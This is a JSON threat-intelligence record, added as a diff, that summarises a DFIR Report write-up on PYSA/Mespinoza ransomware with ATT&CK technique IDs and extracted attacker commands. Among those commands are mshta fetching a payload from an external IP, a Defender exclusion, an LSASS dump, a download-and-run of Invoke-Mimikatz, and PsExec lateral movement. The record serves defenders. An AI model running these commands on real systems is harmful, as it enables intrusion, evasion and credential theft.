@@ -1,0 +1,151 @@
+{
+ "id": "2020-11-23-dfir-report-pysamespinoza-ransomware",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "PYSA/Mespinoza Ransomware",
+ "url": "https://thedfirreport.com/2020/11/23/pysa-mespinoza-ransomware/",
+ "published": "2020-11-23",
+ "summary": "Intro Over the course of 8 hours the PYSA/Mespinoza threat actors used Empire and Koadic as well as RDP to move laterally throughout the environment, grabbing credentials from as many systems as possible on the way to their objective. The threat actors took their time, looking for files and reviewing the backup server before executing […]",
+ "techniques": [
+  "T1133",
+  "T1078",
+  "T1061",
+  "T1218.005",
+  "T1059.001",
+  "T1087.001",
+  "T1018",
+  "T1083",
+  "T1482",
+  "T1087",
+  "T1053.005",
+  "T1570",
+  "T1021.002",
+  "T1021.001",
+  "T1003",
+  "T1003.001",
+  "T1057",
+  "T1071",
+  "T1041",
+  "T1486",
+  "T1218.011"
+ ],
+ "cves": [],
+ "queries": [
+  {
+   "language": "YARA",
+   "title": "Yara",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "mshta http://45.147.231.210:9999/8k6Mq",
+   "program": "mshta.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /create /tn K0adic /tr \"C:\\Windows\\system32\\mshta.exe C:\\ProgramData\\SZWXNUHHDP.hta\" /sc onlogon /ru System /f",
+   "program": "schtasks.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Add-MpPreference -ExclusionExtension \".exe\"",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Extensions\\.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "procdump.exe -accepteula -ma lsass.exe mem.dmp",
+   "program": "procdump.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "IEX (New-Object Net.WebClient).DownloadString(\"https://raw.githubusercontent.com/BC-SECURITY/Empire/master/data/module_source/credentials/Invoke-Mimikatz.ps1\"); Invoke-Mimikatz -Command privilege::debug; Invoke-Mimikatz -DumpCreds",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net.exe group /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net.exe group \"Domain Users\" /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest.exe /dclist:",
+   "program": "nltest.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "mmc.exe C:\\Windows\\system32\\dnsmgmt.msc",
+   "program": "mmc.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "mmc.exe C:\\Windows\\system32\\domain.msc",
+   "program": "mmc.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "mmc.exe C:\\Windows\\system32\\compmgmt.msc /s",
+   "program": "mmc.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "mmc.exe C:\\Windows\\system32\\gpedit.msc",
+   "program": "mmc.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "mmc.exe C:\\Windows\\system32\\diskmgmt.msc",
+   "program": "mmc.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "mmc.exe C:\\Windows\\system32\\wbadmin.msc",
+   "program": "mmc.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "PsExec.exe -d \\\\HOST -u \"DOMAIN\\USER\" -p \"PASSWORD\" -accepteula -s cmd /c \"powershell.exe -ExecutionPolicy Bypass -file \\\\DOMAINCONTROLLER\\share$\\p.ps1\"",
+   "program": "psexec.exe",
+   "section": "Lateral Movement"
+  }
+ ]
+}
